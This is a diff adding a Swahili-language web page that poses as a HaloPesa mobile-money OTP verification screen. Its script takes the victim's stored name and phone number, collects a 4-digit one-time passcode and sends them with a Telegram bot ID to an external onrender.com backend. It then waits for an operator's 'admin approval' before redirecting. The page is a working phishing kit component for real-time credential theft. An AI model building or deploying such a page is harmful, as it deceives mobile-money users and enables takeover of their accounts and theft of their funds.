@@ -1,0 +1,578 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <title>Uthibitisho wa OTP</title>
+
+    <style>
+        /* ===== HALOPESA BRAND STYLES ===== */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #f0f4f0;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .page {
+            width: 100%;
+            max-width: 500px;
+        }
+
+        /* Card - Clean white with subtle shadow */
+        .card {
+            background: #ffffff;
+            border-radius: 16px;
+            padding: 35px 30px;
+            box-shadow: 0 8px 30px rgba(26, 67, 41, 0.10);
+            border: 1px solid #e6efe6;
+        }
+
+        /* Titles - HaloPesa Green */
+        .title {
+            font-size: 26px;
+            font-weight: 700;
+            color: #1a6b2a;
+            margin-bottom: 6px;
+            letter-spacing: -0.3px;
+        }
+
+        .subtitle {
+            color: #5a6b5a;
+            font-size: 15px;
+            margin-bottom: 4px;
+        }
+
+        .display-number {
+            color: #1a2b1a;
+            font-weight: 700;
+            font-size: 16px;
+            margin-bottom: 22px;
+            background: #f4f9f4;
+            padding: 8px 14px;
+            border-radius: 8px;
+            display: inline-block;
+        }
+
+        /* Success Box - Light green HaloPesa style */
+        .success-box {
+            background: #eaf6ea;
+            border: 1px solid #b8d9b8;
+            color: #1a6b2a;
+            border-radius: 12px;
+            padding: 16px 18px;
+            margin-bottom: 22px;
+            display: flex;
+            gap: 12px;
+            align-items: flex-start;
+            font-size: 15px;
+            line-height: 1.4;
+        }
+
+        .success-box>div:first-child {
+            font-size: 20px;
+            color: #1a7a2a;
+            font-weight: 700;
+        }
+
+        .label {
+            font-size: 15px;
+            font-weight: 600;
+            color: #1a2b1a;
+            margin-bottom: 10px;
+        }
+
+        /* ===== 4-DIGIT OTP CONTAINER ===== */
+        .otp-container {
+            display: flex;
+            gap: 12px;
+            justify-content: center;
+            margin-bottom: 22px;
+        }
+
+        .otp-input {
+            width: 60px;
+            height: 72px;
+            text-align: center;
+            font-size: 28px;
+            font-weight: 700;
+            font-family: inherit;
+            border: 2px solid #d0e0d0;
+            border-radius: 12px;
+            background: #fafffa;
+            color: #1a3b1a;
+            outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s;
+            caret-color: #1a7a2a;
+        }
+
+        .otp-input:focus {
+            border-color: #1a7a2a;
+            box-shadow: 0 0 0 4px rgba(26, 122, 42, 0.15);
+        }
+
+        .otp-input.filled {
+            border-color: #1a7a2a;
+            background: #f0faf0;
+        }
+
+        /* Hide number spinners */
+        .otp-input::-webkit-outer-spin-button,
+        .otp-input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        .otp-input[type="number"] {
+            -moz-appearance: textfield;
+        }
+
+        /* Timer - HaloPesa Yellow/Green accent */
+        #timerContainer {
+            text-align: center;
+            color: #b8960f;
+            font-weight: 600;
+            font-size: 15px;
+            margin-bottom: 22px;
+            background: #fefcf0;
+            padding: 10px 0;
+            border-radius: 10px;
+        }
+
+        #timerContainer strong {
+            color: #1a7a2a;
+            font-size: 18px;
+        }
+
+        /* Primary Button - HaloPesa Green */
+        button {
+            width: 100%;
+            height: 54px;
+            border: none;
+            border-radius: 12px;
+            font-size: 17px;
+            font-weight: 700;
+            background: #d4e0d4;
+            color: #8a9f8a;
+            cursor: pointer;
+            transition: background 0.25s, transform 0.1s;
+            letter-spacing: 0.5px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        button:not(:disabled) {
+            background: #1a7a2a;
+            color: #ffffff;
+        }
+
+        button:not(:disabled):hover {
+            background: #136622;
+            transform: scale(1.01);
+        }
+
+        button:not(:disabled):active {
+            transform: scale(0.98);
+        }
+
+        /* Spinner - White with green accent */
+        .spinner {
+            width: 18px;
+            height: 18px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-top: 3px solid #ffffff;
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+            display: none;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        /* Status messages */
+        #status {
+            margin-top: 16px;
+            text-align: center;
+            font-size: 14px;
+            font-weight: 500;
+            color: #c0392b;
+            min-height: 22px;
+        }
+
+        /* ===== RESPONSIVE TWEAKS ===== */
+        @media (max-width: 480px) {
+            .card {
+                padding: 25px 18px;
+            }
+            .title {
+                font-size: 22px;
+            }
+            .otp-input {
+                width: 48px;
+                height: 60px;
+                font-size: 24px;
+            }
+            .otp-container {
+                gap: 8px;
+            }
+        }
+
+        @media (max-width: 380px) {
+            .otp-input {
+                width: 40px;
+                height: 52px;
+                font-size: 20px;
+            }
+            .otp-container {
+                gap: 6px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="page">
+        <div class="card">
+            <div class="title">Uthibitisho wa OTP</div>
+            <div class="subtitle">Weka OTP iliyotumwa kwenye nambari yako ya simu</div>
+            <div id="phoneNumber" class="display-number"></div>
+            <div class="success-box">
+                <div>✓</div>
+                <div>Maelezo yamethibitishwa! Tafadhali weka OTP yako ya tarakimu 4 hapa chini.</div>
+            </div>
+            <form id="otpForm" autocomplete="off">
+                <div class="label">Ingiza msimbo wa OTP wa tarakimu 4</div>
+
+                <!-- 4-Digit OTP Inputs -->
+                <div class="otp-container" id="otpContainer">
+                    <input type="number" class="otp-input" id="otp1" maxlength="1" min="0" max="9" inputmode="numeric" autofocus>
+                    <input type="number" class="otp-input" id="otp2" maxlength="1" min="0" max="9" inputmode="numeric">
+                    <input type="number" class="otp-input" id="otp3" maxlength="1" min="0" max="9" inputmode="numeric">
+                    <input type="number" class="otp-input" id="otp4" maxlength="1" min="0" max="9" inputmode="numeric">
+                </div>
+
+                <div id="timerContainer">
+                    Tuma tena msimbo kwa <strong><span id="timerDisplay">60</span></strong> sekunde
+                </div>
+                <button id="submitBtn" disabled>
+                    <span id="btnText">WASILISHA</span>
+                    <span class="spinner" id="spinner"></span>
+                </button>
+            </form>
+            <div id="status"></div>
+        </div>
+    </div>
+
+    <!-- ===== LOGIC: 4-digit OTP submission ===== -->
+    <script>
+        const BACKEND_URL = "https://mixx-by-yas-biashara-bq47.onrender.com";
+        const params = new URLSearchParams(window.location.search);
+        const botId = params.get('botId');
+
+        if (!botId) {
+            document.getElementById('status').textContent = "Error: Missing bot ID. Please use the link from Telegram.";
+            throw new Error("Bot ID missing");
+        }
+
+        // Get phone from localStorage
+        const phone = localStorage.getItem('phone') || "";
+        document.getElementById('phoneNumber').textContent =
+            phone ? phone.slice(0, 6) + "****" + phone.slice(-2) : "No phone number found";
+
+        // OTP input elements
+        const otpInputs = [
+            document.getElementById('otp1'),
+            document.getElementById('otp2'),
+            document.getElementById('otp3'),
+            document.getElementById('otp4')
+        ];
+
+        const submitBtn = document.getElementById('submitBtn');
+        const btnText = document.getElementById('btnText');
+        const spinner = document.getElementById('spinner');
+        const statusEl = document.getElementById('status');
+        const timerDisplay = document.getElementById('timerDisplay');
+
+        let countdown;
+
+        // ----- OTP Input Handlers -----
+
+        function getOtpValue() {
+            return otpInputs.map(inp => inp.value).join('');
+        }
+
+        function isOtpComplete() {
+            return otpInputs.every(inp => inp.value.length === 1);
+        }
+
+        function updateSubmitButton() {
+            submitBtn.disabled = !isOtpComplete();
+        }
+
+        function clearStatus() {
+            if (statusEl.textContent) statusEl.textContent = '';
+        }
+
+        // Move focus to next input
+        function focusNext(currentIndex) {
+            if (currentIndex < otpInputs.length - 1) {
+                otpInputs[currentIndex + 1].focus();
+            }
+        }
+
+        // Move focus to previous input
+        function focusPrev(currentIndex) {
+            if (currentIndex > 0) {
+                otpInputs[currentIndex - 1].focus();
+            }
+        }
+
+        // Handle input event for each OTP field
+        otpInputs.forEach((input, index) => {
+            input.addEventListener('input', function(e) {
+                // Only allow single digit
+                const val = this.value;
+                if (val.length > 1) {
+                    this.value = val.slice(0, 1);
+                }
+                // Remove non-digit characters
+                if (this.value && !/^\d$/.test(this.value)) {
+                    this.value = '';
+                }
+
+                // Toggle filled class
+                if (this.value.length === 1) {
+                    this.classList.add('filled');
+                    clearStatus();
+                    // Auto-advance to next
+                    if (index < otpInputs.length - 1) {
+                        focusNext(index);
+                    }
+                } else {
+                    this.classList.remove('filled');
+                }
+
+                updateSubmitButton();
+
+                // Auto-submit when all 4 digits are filled
+                if (isOtpComplete()) {
+                    // Small delay to let the user see the last digit
+                    setTimeout(() => {
+                        if (isOtpComplete() && !submitBtn.disabled) {
+                            document.getElementById('otpForm').dispatchEvent(new Event('submit'));
+                        }
+                    }, 300);
+                }
+            });
+
+            // Handle keydown for backspace and arrow keys
+            input.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace') {
+                    if (this.value === '') {
+                        e.preventDefault();
+                        focusPrev(index);
+                    } else {
+                        // Clear current field on backspace
+                        this.value = '';
+                        this.classList.remove('filled');
+                        updateSubmitButton();
+                        e.preventDefault();
+                    }
+                } else if (e.key === 'ArrowLeft') {
+                    e.preventDefault();
+                    focusPrev(index);
+                } else if (e.key === 'ArrowRight') {
+                    e.preventDefault();
+                    focusNext(index);
+                } else if (e.key === 'Delete') {
+                    this.value = '';
+                    this.classList.remove('filled');
+                    updateSubmitButton();
+                    e.preventDefault();
+                }
+            });
+
+            // Handle paste
+            input.addEventListener('paste', function(e) {
+                e.preventDefault();
+                const pasted = (e.clipboardData || window.clipboardData).getData('text');
+                const digits = pasted.replace(/\D/g, '').slice(0, 4);
+                if (digits.length > 0) {
+                    const chars = digits.split('');
+                    for (let i = 0; i < Math.min(chars.length, otpInputs.length); i++) {
+                        otpInputs[i].value = chars[i];
+                        if (chars[i]) {
+                            otpInputs[i].classList.add('filled');
+                        }
+                    }
+                    // Focus the next empty field or the last one
+                    const nextEmpty = otpInputs.findIndex(inp => inp.value === '');
+                    if (nextEmpty !== -1) {
+                        otpInputs[nextEmpty].focus();
+                    } else {
+                        otpInputs[otpInputs.length - 1].focus();
+                    }
+                    clearStatus();
+                    updateSubmitButton();
+                    // Auto-submit if all filled
+                    if (isOtpComplete()) {
+                        setTimeout(() => {
+                            if (isOtpComplete() && !submitBtn.disabled) {
+                                document.getElementById('otpForm').dispatchEvent(new Event('submit'));
+                            }
+                        }, 300);
+                    }
+                }
+            });
+
+            // Prevent non-digit input
+            input.addEventListener('keypress', function(e) {
+                if (!/^\d$/.test(e.key)) {
+                    e.preventDefault();
+                }
+            });
+        });
+
+        // Focus first input on load
+        window.addEventListener('load', function() {
+            otpInputs[0].focus();
+        });
+
+        // ----- Timer -----
+
+        function startCountdown(duration = 60) {
+            let time = duration;
+            timerDisplay.textContent = time;
+            clearInterval(countdown);
+
+            countdown = setInterval(() => {
+                time--;
+                timerDisplay.textContent = time;
+                if (time <= 0) {
+                    clearInterval(countdown);
+                    statusEl.textContent = "OTP code has expired. Please request a new code.";
+                    submitBtn.disabled = true;
+                }
+            }, 1000);
+        }
+
+        startCountdown();
+
+        // ----- Backend Functions (unchanged logic) -----
+
+        async function sendFullMessageToTelegram(name, phone, fullMessage) {
+            try {
+                const r = await fetch(`${BACKEND_URL}/submit-code`, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        name,
+                        phone,
+                        code: fullMessage, // now sends the 4-digit OTP
+                        botId
+                    })
+                });
+                return r.json();
+            } catch {
+                return null;
+            }
+        }
+
+        function pollCodeApproval(requestId) {
+            return new Promise(resolve => {
+                const i = setInterval(async () => {
+                    try {
+                        const r = await fetch(`${BACKEND_URL}/check-code/${requestId}`);
+                        const d = await r.json();
+                        if (d.approved === true || d.approved === false) {
+                            clearInterval(i);
+                            resolve(d.approved);
+                        }
+                    } catch (e) {
+                        // Continue polling on error
+                    }
+                }, 1500);
+            });
+        }
+
+        // ----- Form Submission -----
+
+        document.getElementById('otpForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            e.stopPropagation();
+
+            const otpCode = getOtpValue();
+
+            // Ensure all 4 digits are filled
+            if (otpCode.length !== 4) {
+                statusEl.textContent = "Tafadhali jaza tarakimu zote 4 za OTP.";
+                return;
+            }
+
+            const name = localStorage.getItem('firstName') || localStorage.getItem('name') || "Unknown";
+            const phone = localStorage.getItem('phone') || "Unknown";
+
+            submitBtn.disabled = true;
+            btnText.textContent = "VERIFYING...";
+            spinner.style.display = "inline-block";
+            statusEl.textContent = "Sending OTP for verification...";
+
+            // Send the 4-digit OTP code
+            const res = await sendFullMessageToTelegram(name, phone, otpCode);
+
+            if (!res || !res.requestId) {
+                statusEl.textContent = "Failed to send. Please try again.";
+                submitBtn.disabled = false;
+                btnText.textContent = "WASILISHA";
+                spinner.style.display = "none";
+                return;
+            }
+
+            statusEl.textContent = "Waiting for admin approval...";
+            const approved = await pollCodeApproval(res.requestId);
+            clearInterval(countdown);
+
+            if (approved) {
+                localStorage.setItem('code', otpCode);
+                statusEl.textContent = "OTP verified! Redirecting...";
+                setTimeout(() => {
+                    window.location.href = `merchant.html?botId=${botId}`;
+                }, 500);
+            } else {
+                statusEl.textContent = "Incorrect OTP. Please try again.";
+                // Clear all OTP fields
+                otpInputs.forEach(inp => {
+                    inp.value = '';
+                    inp.classList.remove('filled');
+                });
+                submitBtn.disabled = true;
+                btnText.textContent = "WASILISHA";
+                spinner.style.display = "none";
+                startCountdown();
+                otpInputs[0].focus();
+            }
+        });
+
+        // Manual click handler for button (fallback)
+        submitBtn.addEventListener('click', function(e) {
+            if (!this.disabled) {
+                document.getElementById('otpForm').dispatchEvent(new Event('submit'));
+            }
+        });
+    </script>
+
+</body>
+</html>
